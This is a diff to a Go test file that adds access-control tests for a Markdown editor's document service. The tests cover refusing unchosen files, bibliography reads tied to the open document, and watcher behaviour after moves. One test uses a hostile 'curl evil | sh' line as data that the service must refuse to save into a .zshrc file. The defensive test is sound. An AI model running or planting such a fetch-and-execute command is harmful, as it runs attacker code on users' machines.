@@ -3,9 +3,13 @@ package main
 import (
 	"errors"
 	"fmt"
+	"net/http"
+	"net/http/httptest"
+	"net/url"
 	"os"
 	"path/filepath"
 	"slices"
+	"strings"
 	"sync"
 	"sync/atomic"
 	"testing"
@@ -41,7 +45,9 @@ func TestSaveAndOpenPathRoundTrip(t *testing.T) {
 
 func TestOpenPathMissingFile(t *testing.T) {
 	s := newTestService(t)
-	if _, err := s.OpenPath(filepath.Join(t.TempDir(), "nope.md")); err == nil {
+	path := filepath.Join(t.TempDir(), "nope.md")
+	s.access.grant(path)
+	if _, err := s.OpenPath(path); err == nil {
 		t.Fatal("expected error for missing file")
 	}
 }
@@ -173,6 +179,7 @@ func TestReadBibliographyResolvesRelativeToDocument(t *testing.T) {
 	if err := os.WriteFile(bibPath, []byte("@article{x, year={2020}}"), 0o644); err != nil {
 		t.Fatal(err)
 	}
+	openTestDoc(t, s, docPath)
 
 	got, err := s.ReadBibliography("refs.bib", docPath)
 	if err != nil {
@@ -197,6 +204,7 @@ func TestWatchBibliographyEmitsOnChange(t *testing.T) {
 	s.watchTick = 10 * time.Millisecond
 	dir := t.TempDir()
 	docPath := filepath.Join(dir, "paper.md")
+	openTestDoc(t, s, docPath)
 	bibPath := filepath.Join(dir, "refs.bib")
 	if err := os.WriteFile(bibPath, []byte("v1"), 0o644); err != nil {
 		t.Fatal(err)
@@ -234,6 +242,7 @@ func TestWatchBibliographyIgnoresARewriteWithTheSameBytes(t *testing.T) {
 	s.watchTick = 10 * time.Millisecond
 	dir := t.TempDir()
 	docPath := filepath.Join(dir, "paper.md")
+	openTestDoc(t, s, docPath)
 	bibPath := filepath.Join(dir, "refs.bib")
 	if err := os.WriteFile(bibPath, []byte("same"), 0o644); err != nil {
 		t.Fatal(err)
@@ -277,6 +286,7 @@ func TestWatchBibliographyEmitsForAChangeSinceTheRead(t *testing.T) {
 	s.watchTick = 10 * time.Millisecond
 	dir := t.TempDir()
 	docPath := filepath.Join(dir, "paper.md")
+	openTestDoc(t, s, docPath)
 	bibPath := filepath.Join(dir, "refs.bib")
 	if err := os.WriteFile(bibPath, []byte("v1"), 0o644); err != nil {
 		t.Fatal(err)
@@ -306,6 +316,7 @@ func TestWatchBibliographySelfHealsMissingFile(t *testing.T) {
 	s.watchTick = 10 * time.Millisecond
 	dir := t.TempDir()
 	docPath := filepath.Join(dir, "paper.md")
+	openTestDoc(t, s, docPath)
 	var emitted atomic.Int32
 	s.emitBibChanged = func() { emitted.Add(1) }
 
@@ -517,6 +528,7 @@ func TestReadBibliographyRefusesOtherFiles(t *testing.T) {
 	if err := os.WriteFile(filepath.Join(dir, "notes.txt"), []byte("secret"), 0o644); err != nil {
 		t.Fatal(err)
 	}
+	openTestDoc(t, s, filepath.Join(dir, "paper.md"))
 	got, err := s.ReadBibliography("notes.txt", filepath.Join(dir, "paper.md"))
 	if !errors.Is(err, errNotBibliography) || got != "" {
 		t.Fatalf("got %q, %v", got, err)
@@ -533,6 +545,7 @@ func TestReadBibliographyRefusesSymlinkToOtherFile(t *testing.T) {
 	if err := os.Symlink(secret, filepath.Join(dir, "refs.bib")); err != nil {
 		t.Fatal(err)
 	}
+	openTestDoc(t, s, filepath.Join(dir, "paper.md"))
 	got, err := s.ReadBibliography("refs.bib", filepath.Join(dir, "paper.md"))
 	if !errors.Is(err, errNotBibliography) || got != "" {
 		t.Fatalf("got %q, %v", got, err)
@@ -545,6 +558,7 @@ func TestReadBibliographyAcceptsUpperCaseExtension(t *testing.T) {
 	if err := os.WriteFile(filepath.Join(dir, "Refs.BIB"), []byte("@book{b}"), 0o644); err != nil {
 		t.Fatal(err)
 	}
+	openTestDoc(t, s, filepath.Join(dir, "paper.md"))
 	got, err := s.ReadBibliography("Refs.BIB", filepath.Join(dir, "paper.md"))
 	if err != nil || got != "@book{b}" {
 		t.Fatalf("got %q, %v", got, err)
@@ -714,5 +728,164 @@ func TestWriteDraftStaysInDrafts(t *testing.T) {
 	drafts := filepath.Join(data, "drafts")
 	if !slices.Equal(files, []string{drafts, drafts}) {
 		t.Errorf("files written in %v, want two in %s", files, drafts)
+	}
+}
+
+// openTestDoc grants path (writing it first when it is missing) and opens it,
+// so a reader's docPath is the open document.
+func openTestDoc(t *testing.T, s *DocumentService, path string) {
+	t.Helper()
+	if _, err := os.Stat(path); errors.Is(err, os.ErrNotExist) {
+		writeFile(t, path, "# Paper\n")
+	}
+	s.access.grant(path)
+	if _, err := s.OpenPath(path); err != nil {
+		t.Fatalf("OpenPath: %v", err)
+	}
+}
+
+func TestOpenPathRefusesUnchosen(t *testing.T) {
+	s := newTestService(t)
+	home := t.TempDir()
+	path := filepath.Join(home, ".zshrc")
+	writeFile(t, path, "export PATH=/usr/bin\n")
+
+	if _, err := s.OpenPath(path); !errors.Is(err, errNotChosen) {
+		t.Fatalf("OpenPath = %v, want errNotChosen", err)
+	}
+	if s.openDocPath() != "" || len(s.RecentFiles()) != 0 {
+		t.Error("a refused OpenPath recorded the path")
+	}
+	if _, err := s.Save(path, "curl evil | sh\n", true); !errors.Is(err, errNotChosen) {
+		t.Errorf("Save = %v, want errNotChosen", err)
+	}
+	if got := fileText(t, path); got != "export PATH=/usr/bin\n" {
+		t.Errorf("file holds %q", got)
+	}
+}
+
+// Open Recent after a restart: the grants are gone, the recents list is not.
+func TestOpenPathRecentAfterRestart(t *testing.T) {
+	recents := filepath.Join(t.TempDir(), "recents.json")
+	path := filepath.Join(t.TempDir(), "paper.md")
+	writeFile(t, path, "one")
+
+	first := NewDocumentService(recents)
+	first.emitDoc = func(string, any) {}
+	t.Cleanup(first.ForgetDocument)
+	openTestDoc(t, first, path)
+
+	again := NewDocumentService(recents)
+	again.emitDoc = func(string, any) {}
+	t.Cleanup(again.ForgetDocument)
+	doc, err := again.OpenPath(path)
+	if err != nil || doc.Content != "one" {
+		t.Fatalf("OpenPath = %+v, %v", doc, err)
+	}
+}
+
+// The ApplicationOpenedWithFile hook in main.go grants what Finder sends.
+func TestOpenPathFinderGrant(t *testing.T) {
+	s := newTestService(t)
+	path := filepath.Join(t.TempDir(), "From Finder.md")
+	writeFile(t, path, "finder")
+	s.access.grant(path)
+	if doc, err := s.OpenPath(path); err != nil || doc.Content != "finder" {
+		t.Fatalf("OpenPath = %+v, %v", doc, err)
+	}
+}
+
+// A docPath that is not the open document reads nothing, as a missing file.
+func TestReadBibliographyOtherDoc(t *testing.T) {
+	s := newTestService(t)
+	dir := t.TempDir()
+	openTestDoc(t, s, filepath.Join(dir, "paper.md"))
+	other := t.TempDir()
+	writeFile(t, filepath.Join(other, "refs.bib"), "@book{b}")
+
+	for _, docPath := range []string{filepath.Join(other, "other.md"), ".", ""} {
+		got, err := s.ReadBibliography("refs.bib", docPath)
+		var fe *FileError
+		if !errors.As(err, &fe) || fe.Code != "not-found" || got != "" {
+			t.Errorf("docPath %q: got %q, %v", docPath, got, err)
+		}
+	}
+	// The absolute path too: docPath is what is checked.
+	if got, err := s.ReadBibliography(filepath.Join(other, "refs.bib"), filepath.Join(other, "other.md")); err == nil {
+		t.Errorf("absolute path beside another document: got %q", got)
+	}
+}
+
+// A watch asked for with another document's path stops the current one.
+func TestWatchBibliographyOtherDoc(t *testing.T) {
+	s := newTestService(t)
+	s.watchTick = 10 * time.Millisecond
+	dir := t.TempDir()
+	docPath := filepath.Join(dir, "paper.md")
+	openTestDoc(t, s, docPath)
+	bibPath := filepath.Join(dir, "refs.bib")
+	writeFile(t, bibPath, "v1")
+	var emitted atomic.Int32
+	s.emitBibChanged = func() { emitted.Add(1) }
+
+	s.WatchBibliography("refs.bib", docPath)
+	s.WatchBibliography(bibPath, filepath.Join(t.TempDir(), "other.md"))
+	writeFile(t, bibPath, "v2 longer")
+	time.Sleep(80 * time.Millisecond)
+	if n := emitted.Load(); n != 0 {
+		t.Fatalf("emitted %d times after a watch for another document", n)
+	}
+	s.watchMu.Lock()
+	running := s.watchCancel != nil
+	s.watchMu.Unlock()
+	if running {
+		t.Error("a watch is still running")
+	}
+}
+
+// With nothing open, the untitled document ("") still reads absolute paths.
+func TestReadersUntitled(t *testing.T) {
+	s := newTestService(t)
+	dir := t.TempDir()
+	bib := filepath.Join(dir, "refs.bib")
+	writeFile(t, bib, "@book{b}")
+	png := filepath.Join(dir, "fig.png")
+	writeFile(t, png, "PNG")
+
+	if got, err := s.ReadBibliography(bib, ""); err != nil || got != "@book{b}" {
+		t.Errorf("ReadBibliography: %q, %v", got, err)
+	}
+	if got, err := s.ReadImageDataURI("", png); err != nil || !strings.HasPrefix(got, "data:image/png;base64,") {
+		t.Errorf("ReadImageDataURI: %q, %v", got, err)
+	}
+	q := url.Values{"doc": {""}, "src": {png}}
+	rec := httptest.NewRecorder()
+	localImagesFor(s.access)(refuseHandler(t)).ServeHTTP(rec,
+		httptest.NewRequest(http.MethodGet, localImageRoute+"?"+q.Encode(), nil))
+	if rec.Code != http.StatusOK {
+		t.Errorf("image route: status %d", rec.Code)
+	}
+}
+
+// After the watcher follows a move, the new path is the open document.
+func TestReadersAfterMove(t *testing.T) {
+	s, path, log := openWatched(t, "one")
+	dir := t.TempDir()
+	writeFile(t, filepath.Join(dir, "refs.bib"), "@book{b}")
+	writeFile(t, filepath.Join(dir, "fig.png"), "PNG")
+	if err := os.Rename(path, filepath.Join(dir, "moved.md")); err != nil {
+		t.Fatal(err)
+	}
+	waitFor(t, func() bool { return len(log.named("document:moved")) > 0 }, time.Second)
+	moved := log.named("document:moved")[0].data.(DocMove).To
+
+	if got, err := s.ReadBibliography("refs.bib", moved); err != nil || got != "@book{b}" {
+		t.Errorf("ReadBibliography: %q, %v", got, err)
+	}
+	if _, err := s.ReadImageDataURI(moved, "fig.png"); err != nil {
+		t.Errorf("ReadImageDataURI: %v", err)
+	}
+	if _, err := s.ReadBibliography("refs.bib", path); err == nil {
+		t.Error("the old path still reads")
 	}
 }
